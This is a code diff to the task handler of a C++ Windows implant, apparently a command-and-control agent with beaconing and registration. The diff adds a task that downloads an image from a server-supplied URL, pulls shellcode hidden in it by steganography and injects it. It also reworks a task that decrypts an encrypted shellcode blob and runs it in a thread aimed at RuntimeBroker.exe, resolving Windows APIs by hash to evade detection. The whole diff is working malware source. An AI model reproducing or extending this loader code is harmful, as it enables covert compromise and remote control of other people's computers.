@@ -1,16 +1,18 @@
 #include "agent.h"
 #include "core/agent.h"
-#include "execute/execute.h"
 #include "AgentConfig.h"
 #include "GetTargetInfo.h"
 #include "network/network.h"
 #include "Utils/Utils.hpp"
+#include "execute/execute.h"
+#include "execute/steganography.h"
 #include "crypto/crypto.h"
 #include "Utils/json.h"
 #include "api_resolver/resolver.h"
 #include "crt/mymemory.h"
 #include "crt/Mystring.h"
 #include "crt/vector.h"
+#include "crt/MyWstring.h"
 #include <windows.h>
 
 static long long UnixTimeNow() {
@@ -92,37 +94,89 @@ MyString RegisterAgent(TargetInfo &info, AgentConfig &cfg) {
 }
 
 static bool TaskHandler(AgentConfig &cfg, const Json &task) {
-    if (!task.contains(MyString("shellcode"))) return false;
 
-    const Json& sc = task[MyString("shellcode")];
-    if (!sc.is_object()) {
-        ReportResult(cfg, MyString("shellcode: invalid format"));
-        return false;
+    if (task.contains(MyString("stage_url"))) {
+        const Json& su = task[MyString("stage_url")];
+        if (!su.is_object()) {
+            ReportResult(cfg, MyString("stage_url: invalid format"));
+            return false;
+        }
+
+        MyString url = su.value(MyString("url"), MyString(""));
+        if (url.empty()) {
+            ReportResult(cfg, MyString("stage_url: empty"));
+            return false;
+        }
+
+        wchar_t wurl[512] = { 0 };
+        for (usize i = 0; i < url.size() && i < 511; i++) {
+            wurl[i] = (wchar_t)url[i];
+        }
+
+        ImageInfo img = GetImage(wurl);
+        if (img.ImageBlob.empty()) {
+            ReportResult(cfg, MyString("stage_url: download failed"));
+            return false;
+        }
+
+        ImageInfo sc = ExtractShellCode(img.ImageBlob);
+        if (sc.shellcode.empty()) {
+            ReportResult(cfg, MyString("stage_url: no shellcode in image"));
+            return false;
+        }
+
+        if (!LocalShellcodeInject(sc.shellcode)) {
+            ReportResult(cfg, MyString("stage_url: inject failed"));
+            return false;
+        }
+
+        ReportResult(cfg, MyString("stage_url: injected"));
+        return true;
     }
 
-    MyString key_b64  = sc.value(MyString("key"),  MyString(""));
-    MyString iv_b64   = sc.value(MyString("iv"),   MyString(""));
-    MyString blob_b64 = sc.value(MyString("blob"), MyString(""));
+    if (task.contains(MyString("shellcode"))) {
+        const Json& sc = task[MyString("shellcode")];
+        if (!sc.is_object()) {
+            ReportResult(cfg, MyString("shellcode: invalid format"));
+            return false;
+        }
 
-    if (key_b64.empty() || iv_b64.empty() || blob_b64.empty()) {
-        ReportResult(cfg, MyString("shellcode: missing fields"));
-        return false;
+        MyString key_b64  = sc.value(MyString("key"),  MyString(""));
+        MyString iv_b64   = sc.value(MyString("iv"),   MyString(""));
+        MyString blob_b64 = sc.value(MyString("blob"), MyString(""));
+
+        if (key_b64.empty() || iv_b64.empty() || blob_b64.empty()) {
+            ReportResult(cfg, MyString("shellcode: missing fields"));
+            return false;
+        }
+
+        Vector<BYTE> shellcode = decryptShellCode(key_b64, iv_b64, blob_b64);
+
+        if (shellcode.empty()) {
+            ReportResult(cfg, MyString("shellcode empty"));
+            return false;
+        }
+        PVOID k32 = GetModuleBaseByHash(H_KERNEL32_DLL,false);
+        if(!k32) return false;
+        pCreateThread         MyCreateThread         = (pCreateThread)        GetExportByHash(k32, H_CREATETHREAD);
+        pWaitForSingleObject  MyWaitForSingleObject  = (pWaitForSingleObject) GetExportByHash(k32, H_WAITFORSINGLEOBJECT);
+        pCloseHandle          MyCloseHandle          = (pCloseHandle)         GetExportByHash(k32, H_CLOSEHANDLE);
+        MyWString path = L"C:\\Windows\\System32\\RuntimeBroker.exe";
+        ThreadConfig* tcfg = new ThreadConfig();
+        tcfg->shellcode = &shellcode;
+        tcfg->targetPath = &path;
+        HANDLE h = MyCreateThread(nullptr, 0, PayloadThread, tcfg, 0, nullptr);
+        if(h){
+            MyWaitForSingleObject(h,INFINITE);
+            MyCloseHandle(h);
+            delete tcfg;
+            
+        }
+        ReportResult(cfg, MyString("shellcode completed"));
+        return true;
     }
 
-    Vector<BYTE> shellcode = decryptShellCode(key_b64, iv_b64, blob_b64);
-
-    if (shellcode.empty()) {
-        ReportResult(cfg, MyString("shellcode empty"));
-        return false;
-    }
-
-    bool ok = PeMapExecute(shellcode);
-    if (!ok) {
-        ReportResult(cfg, MyString("shellcode failed"));
-        return false;
-    }
-
-    return true;
+    return false;
 }
 
 bool sendBeacon(AgentConfig &cfg) {
